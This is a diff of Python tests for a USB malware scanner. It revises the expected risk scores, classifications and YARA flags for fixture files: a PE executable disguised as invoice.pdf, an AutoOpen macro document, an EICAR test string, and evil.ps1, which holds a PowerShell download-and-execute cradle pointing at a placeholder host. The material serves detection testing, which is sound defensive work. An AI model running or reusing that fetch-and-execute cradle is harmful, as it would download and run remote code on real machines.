@@ -245,14 +245,24 @@ def test_entropy_magic_metadata_and_risk_scoring(tmp_path: Path) -> None:
     assert FLAG_HIGH_ENTROPY not in by_path["photo.png"].flags
     assert by_path["photo.png"].risk_score == 0
 
-    # Disguised PE PDF triggers mismatch + YARA + critical risk score + PE COFF metadata
+    # Disguised PE PDF triggers mismatch + masquerade YARA + PE COFF metadata. Masquerading is
+    # heuristic evidence (no malware signature): classified "suspicious", score capped at 79
+    # (risk_level "high"), but strong enough to recommend containment.
     assert by_path["invoice.pdf"].file_type == "PE Executable (MZ/PE)"
     assert FLAG_EXTENSION_MISMATCH in by_path["invoice.pdf"].flags
+    assert "yara:Disguised_PE_Executable" in by_path["invoice.pdf"].flags
     assert by_path["invoice.pdf"].metadata["pe_info"]["architecture"] == "x64 (64-bit)"
     assert by_path["invoice.pdf"].metadata["pe_info"]["sections"] == 4
-    assert by_path["invoice.pdf"].risk_score >= 80
-    assert by_path["invoice.pdf"].risk_level == "critical"
+    assert 50 <= by_path["invoice.pdf"].risk_score <= 79
+    assert by_path["invoice.pdf"].risk_level == "high"
+    assert by_path["invoice.pdf"].classification == "suspicious"
+    assert by_path["invoice.pdf"].is_threat is True
+    assert res.has_threats is True
     assert res.max_risk_score == by_path["invoice.pdf"].risk_score
+    # System Volume Information is excluded by policy and reported, not silently dropped
+    details = res.to_details()
+    assert details["excluded_count"] == 1
+    assert details["excluded_paths"] == ["System Volume Information"]
     _ = _os.name
 
 
@@ -265,7 +275,7 @@ def test_winerror_225_virus_quarantine_produces_critical_finding(monkeypatch, tm
         exc.winerror = 225
         raise exc
 
-    monkeypatch.setattr("usb_analyzer.storage_scanner.scanner.analyze_file_stream", raise_win225)
+    monkeypatch.setattr("usb_analyzer.storage_scanner.scanner._analyze_content", raise_win225)
     res = scan_path(tmp_path)
 
     assert res.has_threats is True
@@ -282,43 +292,63 @@ def test_winerror_225_virus_quarantine_produces_critical_finding(monkeypatch, tm
 def test_evidence_based_classification_and_confidence(tmp_path: Path) -> None:
     from usb_analyzer.storage_scanner.signatures import SignatureEngine
 
-    # 1. Benign document -> informational
+    # 1. Benign, fully inspected document -> clean (C1 has no "informational")
     (tmp_path / "notes.txt").write_text("Quarterly budget summary.\naction = allow\n", encoding="utf-8")
 
-    # 2. Standalone risky extension -> low_suspicious (NOT confirmed_malicious)
+    # 2. Standalone risky extension (active content, nothing else found) -> untrusted
     (tmp_path / "tool.exe").write_bytes(b"plain non-malicious placeholder bytes")
 
-    # 3. Standalone high entropy blob -> low_suspicious (NOT confirmed_malicious)
+    # 3. Standalone high entropy blob -> suspicious, low confidence (NOT confirmed_malicious)
     (tmp_path / "random.bin").write_bytes(bytes(range(256)) * 16)
 
-    # 4. Macro AutoExec inside .docm -> medium_suspicious (NEVER confirmed_malicious)
+    # 4. Macro AutoExec text in a .docm that is not a real OOXML container -> suspicious, and the
+    #    unparsable macro container is reported as a coverage gap (NEVER confirmed_malicious)
     (tmp_path / "report.docm").write_bytes(b"Sub AutoOpen()\nMsgBox \"Hello\"\nEnd Sub\n")
 
-    # 5. Critical PowerShell download cradle -> confirmed_malicious
+    # 5. PowerShell download-and-execute cradle -> high-risk heuristic: suspicious + containment
+    #    (behavioural rules are medium confidence; e.g. Chocolatey's installer uses the same idiom)
+    # 6. EICAR test string -> confirmed_malicious
     (tmp_path / "evil.ps1").write_text(
         "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://example.invalid/x.ps1')",
         encoding="utf-8",
     )
+    from usb_analyzer.storage_scanner.signatures import EICAR_STRING
+
+    # Embedded after a prefix so host real-time AV does not intercept the canonical test file.
+    (tmp_path / "eicar_test.txt").write_bytes(b"embedded test signature: " + EICAR_STRING + b" end")
 
     res = scan_path(tmp_path, signature_engine=SignatureEngine())
     by_path = {f.path: f for f in res.files}
 
-    assert by_path["notes.txt"].classification == "informational"
-    assert by_path["notes.txt"].confidence == "low"
+    assert by_path["notes.txt"].classification == "clean"
+    assert by_path["notes.txt"].confidence == "medium"
+    assert by_path["notes.txt"].coverage["complete"] is True
 
-    assert by_path["tool.exe"].classification == "low_suspicious"
+    assert by_path["tool.exe"].classification == "untrusted"
     assert by_path["tool.exe"].confidence == "low"
 
-    assert by_path["random.bin"].classification == "low_suspicious"
+    assert by_path["random.bin"].classification == "suspicious"
     assert by_path["random.bin"].confidence == "low"
 
-    assert by_path["report.docm"].classification == "medium_suspicious"
-    assert by_path["report.docm"].confidence == "medium"
+    assert by_path["report.docm"].classification == "suspicious"
     assert by_path["report.docm"].classification != "confirmed_malicious"
+    assert "yara:Macro_AutoExec" in by_path["report.docm"].flags
+    assert "office_macro_container_unparsed" in by_path["report.docm"].flags
+    assert by_path["report.docm"].coverage["complete"] is False
 
-    assert by_path["evil.ps1"].classification == "confirmed_malicious"
-    assert by_path["evil.ps1"].confidence == "high"
-    assert any(m["rule"] == "PowerShell_Download_Cradle" for m in by_path["evil.ps1"].yara_matches)
+    evil = by_path["evil.ps1"]
+    assert evil.classification == "suspicious"
+    assert evil.confidence in ("medium", "high")
+    assert 50 <= evil.risk_score <= 79
+    assert evil.is_threat is True
+    match = next(m for m in evil.yara_matches if m["rule"] == "PowerShell_Download_Cradle")
+    assert match["confidence"] == "medium" and match["source"] == "yara-x"
+
+    eicar = by_path["eicar_test.txt"]
+    assert eicar.classification == "confirmed_malicious"
+    assert eicar.confidence == "high"
+    assert eicar.risk_score == 100
+    assert res.to_details()["classification"] == "confirmed_malicious"
 
 
 def test_probe_antivirus_capabilities_honest_states(monkeypatch, tmp_path: Path) -> None:
